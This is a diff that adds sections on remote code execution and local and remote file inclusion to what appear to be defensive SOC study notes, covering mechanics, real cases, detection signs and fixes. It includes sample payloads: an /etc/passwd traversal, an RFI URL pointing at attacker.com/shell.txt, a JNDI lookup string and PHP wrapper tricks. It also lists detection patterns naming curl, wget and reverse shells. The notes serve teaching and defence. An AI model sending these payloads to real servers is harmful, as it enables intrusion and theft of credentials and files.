@@ -749,3 +749,100 @@ The Samy worm, 2005. A stored XSS flaw on MySpace let a script spread to over a 
 5. Keep frameworks and libraries updated, and test with the OWASP Top 10 as a checklist.
 
 **MITRE ATT&CK:** T1190 (Exploit Public-Facing Application), T1110 (Brute Force)
+
+
+## 14. Remote Code Execution (RCE)
+
+Remote code execution is when an attacker runs their own commands or code on a target system from a remote location, usually over the network and without a login. It is one of the most serious flaws because it often gives the attacker the same rights as the vulnerable application.
+
+### How RCE works
+- **Untrusted input reaches something that runs code:** a command, a template, an object being deserialized, or a library function that evaluates input.
+- **Runs with the app's privileges:** if the service runs as root or SYSTEM, so does the attacker's code.
+- **Often a first step:** RCE is usually the entry point, followed by privilege escalation and lateral movement.
+
+### How attackers perform RCE
+- **Command injection:** user input is passed into an OS command, so the attacker adds their own with `;`, `&&` or `|`.
+- **Insecure deserialization:** the app rebuilds an object from attacker-controlled data, which triggers code during the process.
+- **Exploiting unpatched software:** a known flaw in a public-facing service, library, or protocol (see the real cases).
+- **File upload flaws:** a web shell is uploaded and then opened in the browser.
+- **Server-side template injection:** input is evaluated as template code on the server.
+- **Chaining from other flaws:** LFI and RFI (note 15) and SQL injection (note 2) can lead to RCE.
+
+### The risks
+- Full compromise of the server and the data on it.
+- Malware, ransomware, or crypto miners installed.
+- A foothold inside the network for lateral movement.
+- Data theft and service disruption.
+
+### Real cases
+- **Log4Shell, 2021 (CVE-2021-44228):** a crafted string logged by Apache Log4j made the server fetch and run attacker code through a JNDI lookup. CVSS 10.0.
+- **Equifax, 2017:** the breach started with an unpatched Apache Struts flaw (CVE-2017-5638).
+- **WannaCry, 2017:** spread using EternalBlue, an SMB remote code execution flaw (CVE-2017-0144).
+
+### Detection (SOC view)
+- A web server or app process starting a shell or interpreter, such as `w3wp.exe` or `httpd` spawning `cmd.exe`, `powershell.exe` or `sh`.
+- Shell characters or commands in request parameters: `;`, `&&`, `|`, `` ` ``, `$(...)`, `whoami`, `id`, `curl`, `wget`.
+- Log4Shell strings such as `${jndi:ldap://` in request headers or logs.
+- Outbound connections from a server to unknown IPs right after a suspicious request (reverse shell, payload download).
+- New files in web directories, or new scheduled tasks and services on the server.
+- Log sources: web server and WAF logs, EDR process telemetry, firewall and proxy logs.
+- Tier 1 response: confirm the process chain on the host, isolate it if code execution is confirmed, check for outbound C2, escalate.
+
+### Solution
+- Patch internet-facing systems quickly, and prioritize known exploited vulnerabilities.
+- Validate and sanitize input. Avoid passing user input to shell commands; use safe APIs instead.
+- Do not deserialize untrusted data.
+- Run services with least privilege, and isolate them with containers or segmentation.
+- Use a WAF and egress filtering to block reverse shells and payload downloads.
+- Use EDR to alert on unusual child processes from server software.
+
+**MITRE ATT&CK:** T1190 (Exploit Public-Facing Application), T1059 (Command and Scripting Interpreter)
+
+
+## 15. Local File Inclusion (LFI) and Remote File Inclusion (RFI)
+
+File inclusion flaws happen when a web application builds a file path from user input and then loads that file. They are common in PHP apps. In LFI the attacker makes the app load a file that already exists on the server. In RFI the attacker makes the app load a file from a server they control.
+
+### How file inclusion works
+- **User input in a file path:** a URL like `page.php?page=about.php` takes the file name from the user.
+- **Missing validation:** the app does not check which file is being requested.
+- **Result:** the app reads or executes whatever file the attacker points it to.
+- **RFI requirement:** in PHP, RFI only works when `allow_url_include` is enabled, which is off by default. LFI does not need any special setting.
+
+### How attackers perform LFI and RFI
+- **Directory traversal:** using `../` sequences (or encoded versions like `%2e%2e%2f`) to climb out of the intended folder, for example `?page=../../../../etc/passwd`.
+- **Reading sensitive files:** `/etc/passwd`, application config files with database passwords, and SSH keys.
+- **PHP wrappers:** `php://filter` to read source code encoded in Base64, and `data://` or `expect://` to run code in some setups.
+- **Log poisoning (LFI to RCE):** the attacker puts PHP code into a log file (for example through the User-Agent header), then includes that log file so the code runs.
+- **RFI:** `?page=http://attacker.com/shell.txt` makes the server load and run the attacker's script.
+- **Null byte and extension tricks:** used on older systems to get around a forced file extension.
+
+### The risks
+- Disclosure of source code, credentials, and config files.
+- Remote code execution on the server (see note 14).
+- Web shell installed for persistence.
+- Full server takeover and use as a pivot point into the network.
+
+### Real case
+- **Citrix ADC and Gateway, CVE-2019-19781:** a path traversal flaw that let unauthenticated attackers reach files they should not and execute code. It was widely exploited in early 2020. This is a traversal flaw rather than a classic PHP inclusion bug, but it shows the same file-path weakness leading to RCE.
+
+### Detection (SOC view)
+- `../`, `..%2f`, `%2e%2e%2f` or double-encoded versions in request parameters.
+- Requests for `/etc/passwd`, `/etc/shadow`, `boot.ini`, `win.ini` or `web.config` in parameters.
+- `php://`, `data://`, `expect://`, or `file://` in parameters.
+- A parameter that normally holds a file name now containing `http://` or `https://` (RFI).
+- A burst of requests from one IP cycling through different traversal depths.
+- The web server making an outbound request to an unfamiliar host right after such a request.
+- Log sources: web server access and error logs, WAF logs, EDR on the web server.
+- Tier 1 response: check whether the request returned a 200 with file content, look for follow-up requests to a new or odd file, check the host for a web shell, escalate.
+
+### Solution
+- Do not build file paths from user input. Use a fixed allowlist of files, or map an ID to a file name on the server.
+- If user input must be used, validate it strictly and strip path separators and traversal sequences.
+- Keep `allow_url_include` and `allow_url_fopen` disabled in PHP unless truly needed.
+- Run the web server with least privilege and restrict file access (for example with `open_basedir` in PHP).
+- Keep sensitive files and logs outside the web root and out of reach of the web server account.
+- Use a WAF with rules for traversal and wrapper patterns.
+- Keep applications, CMS platforms, and plugins patched.
+
+**MITRE ATT&CK:** T1190 (Exploit Public-Facing Application), T1505.003 (Server Software Component: Web Shell)
